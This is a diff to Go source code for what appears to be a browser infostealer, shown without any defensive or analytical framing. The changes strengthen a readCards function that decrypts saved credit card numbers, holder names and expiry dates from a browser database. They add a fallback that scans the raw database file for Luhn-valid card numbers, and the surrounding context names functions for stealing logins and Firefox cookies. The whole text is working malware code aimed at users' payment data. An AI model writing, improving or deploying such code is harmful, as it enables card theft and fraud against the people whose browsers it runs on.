@@ -328,7 +328,7 @@ func readLogins(dbPath string, key []byte, limit int) []loginRow {
 func readCards(dbPath string, key []byte, limit int) []string {
 	db, copy, err := openCopy(dbPath)
 	if err != nil {
-		return nil
+		return scanCardsRaw(dbPath, limit)
 	}
 	defer func() {
 		db.Close()
@@ -339,7 +339,7 @@ func readCards(dbPath string, key []byte, limit int) []string {
 	rows, err := db.Query(`SELECT card_number_encrypted, name_on_card, expiration_month, expiration_year
 		FROM credit_cards LIMIT ?`, limit)
 	if err != nil {
-		return nil
+		return scanCardsRaw(dbPath, limit)
 	}
 	defer rows.Close()
 
@@ -352,12 +352,82 @@ func readCards(dbPath string, key []byte, limit int) []string {
 			continue
 		}
 		number := decryptValue(key, sealed)
-		if number == "" {
+		if number == "" || !luhnValid(number) {
 			continue
 		}
 		out = append(out, number+"|"+holder+"|"+strconvItoa(month)+"/"+strconvItoa(year))
 	}
+	if len(out) == 0 {
+		return scanCardsRaw(dbPath, limit)
+	}
 	return out
+}
+
+// scanCardsRaw is the fallback for browsers that only keep card data in the autofill blobs.
+// Every candidate is Luhn-checked so random long numbers are dropped.
+func scanCardsRaw(dbPath string, limit int) []string {
+	raw, err := readShared(dbPath)
+	if err != nil || len(raw) > 24*1024*1024 {
+		return nil
+	}
+	text := string(raw)
+	var out []string
+	seen := map[string]bool{}
+
+	for i := 0; i < len(text) && len(out) < limit; i++ {
+		c := text[i]
+		if c < '0' || c > '9' {
+			continue
+		}
+		j := i
+		var digits []byte
+		for j < len(text) {
+			ch := text[j]
+			if ch >= '0' && ch <= '9' {
+				digits = append(digits, ch)
+				j++
+				continue
+			}
+			if ch == ' ' || ch == '-' {
+				j++
+				continue
+			}
+			break
+		}
+		number := string(digits)
+		if len(number) >= 13 && len(number) <= 19 && !seen[number] && luhnValid(number) {
+			seen[number] = true
+			out = append(out, number+"||/")
+		}
+		i = j
+	}
+	return out
+}
+
+func luhnValid(input string) bool {
+	digits := make([]int, 0, len(input))
+	for _, r := range input {
+		if r >= '0' && r <= '9' {
+			digits = append(digits, int(r-'0'))
+		}
+	}
+	if len(digits) < 13 || len(digits) > 19 {
+		return false
+	}
+	sum := 0
+	double := false
+	for i := len(digits) - 1; i >= 0; i-- {
+		value := digits[i]
+		if double {
+			value *= 2
+			if value > 9 {
+				value -= 9
+			}
+		}
+		sum += value
+		double = !double
+	}
+	return sum%10 == 0
 }
 
 // readFirefoxCookies reads the plaintext moz_cookies table.
